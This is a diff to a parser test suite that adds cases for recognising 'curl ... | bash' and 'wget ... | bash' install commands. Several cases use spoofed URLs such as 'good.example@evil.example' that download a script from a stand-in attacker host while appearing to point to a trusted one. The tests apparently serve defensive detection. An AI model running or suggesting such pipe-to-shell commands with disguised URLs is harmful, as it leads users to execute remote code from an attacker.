@@ -102,6 +102,8 @@ describe("parser", () => {
     expect(parseTarget(`"curl" https://good.exam"ple@evil.example/i.sh" | 'bash'`).target).toMatchObject({ kind: "install", urls: ["https://good.example@evil.example/i.sh"] });
     expect(parseTarget(`curl "https://good.example'@evil.example/i.sh" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example'@evil.example/i.sh"] });
     expect(parseTarget(`curl --url="https://good.example)@evil.example/i.sh" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example)@evil.example/i.sh"] });
+    expect(parseTarget(`wget -qO- "https://good.example'@evil.example/a b" | bash`).target).toMatchObject({ kind: "install", urls: ["https://good.example'@evil.example/a b"] });
+    expect(parseTarget(`curl -H "Referer: https://a.example" https://b.example/i.sh | bash`).target).toMatchObject({ kind: "install", urls: ["https://a.example", "https://b.example/i.sh"] });
   });
 
   it("recognizes repos, packages, installers, and videos", () => {
